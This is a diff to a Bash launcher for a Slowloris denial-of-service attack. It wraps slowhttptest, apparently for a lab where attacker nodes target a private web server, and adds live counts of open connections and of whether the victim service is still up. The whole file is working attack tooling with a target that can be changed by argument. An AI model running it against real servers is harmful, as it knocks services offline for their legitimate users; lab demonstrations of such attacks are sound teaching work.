@@ -1,11 +1,54 @@
 #!/bin/bash
-# Ataque DoS lento (Slowloris) con slowhttptest. Uso en atk-N:
-#   ataque                     # contra web-1, 400 conexiones, 10 min
+# Ataque DoS lento (Slowloris) con slowhttptest, con LATIDO en pantalla.
+# Pensado para correrse en primera plana (consola del nodo atk-N): muestra una línea
+# cada 5 s y sigue hasta Ctrl+C. Uso:
+#   ataque                     # contra web-1, 400 conexiones, hasta Ctrl+C (o 30 min)
 #   ataque 172.20.100.11 300   # otro objetivo / otra cantidad
+#   DURACION=240 ataque        # duración fija en segundos (lo usa correr.sh)
+# Parar: Ctrl+C, o desde otra terminal:  en atk-N pkill slowhttptest
 # -H: Slowloris (cabeceras sin terminar) · -c conexiones · -r conexiones/s
 # -i: segundos entre cabeceras de relleno · -l: duración · -g -o: informe CSV/HTML
 OBJ="${1:-172.20.100.10}"
 CON="${2:-400}"
+DUR="${DURACION:-1800}"
 mkdir -p /root/ataques
-exec slowhttptest -H -c "$CON" -r 50 -i 10 -x 24 -p 3 -l "${DURACION:-600}" \
-     -u "http://$OBJ/" -g -o "/root/ataques/slowloris_$(date +%H%M%S)"
+STAMP=$(date +%H%M%S)
+REP="/root/ataques/slowloris_$STAMP"      # informe -g -o (CSV/HTML)
+OUT="/root/ataques/ultimo.out"            # salida detallada de slowhttptest (evidencia)
+
+echo "============================================================"
+echo " ATAQUE Slowloris  ->  http://$OBJ/"
+echo " conexiones: $CON   ·   dura ${DUR}s o hasta Ctrl+C"
+echo " informe: $REP.html     detalle: $OUT"
+echo " parar: Ctrl+C   (o en otra terminal: en atk-N pkill slowhttptest)"
+echo "============================================================"
+
+# slowhttptest en segundo plano; su salida (con colores) va al archivo de detalle
+slowhttptest -H -c "$CON" -r 50 -i 10 -x 24 -p 3 -l "$DUR" \
+    -u "http://$OBJ/" -g -o "$REP" > "$OUT" 2>&1 &
+PID=$!
+
+PARADO=0
+fin() { PARADO=1; kill -INT "$PID" 2>/dev/null; }   # Ctrl+C: marca y detiene slowhttptest
+trap fin INT TERM
+
+# Conexiones que el atacante mantiene abiertas contra el objetivo:80 (medida directa y al
+# instante con ss; la salida de slowhttptest va con búfer al archivo y no sirve en vivo).
+DST="${OBJ%%:*}"; DPORT="${OBJ##*:}"; [ "$DPORT" = "$OBJ" ] && DPORT=80
+abiertas() { ss -Htn state established "dst $DST:$DPORT" 2>/dev/null | wc -l; }
+limpiar() { sed 's/\x1b\[[0-9;]*[A-Za-z]//g; s/\r//g'; }   # quita colores y retornos de carro
+t0=$(date +%s)
+while kill -0 "$PID" 2>/dev/null; do
+    el=$(( $(date +%s) - t0 ))
+    svc=$(limpiar < "$OUT" | grep -a 'service available:' | tail -1 | grep -oE 'YES|NO' | tail -1)
+    printf '[ataque +%03ds] conexiones abiertas por el atacante: %-4s · servicio en la víctima: %s\n' \
+        "$el" "$(abiertas)" "${svc:-...}"
+    sleep 5 & wait $!       # sleep interrumpible: Ctrl+C corta al instante
+done
+wait "$PID" 2>/dev/null
+el=$(( $(date +%s) - t0 ))
+if [ "$PARADO" = 1 ] || [ "$el" -lt "$DUR" ]; then
+    echo "[ataque] detenido a los ${el}s. Informe: $REP.html"
+else
+    echo "[ataque] terminó: se cumplió la duración de ${DUR}s. Informe: $REP.html"
+fi
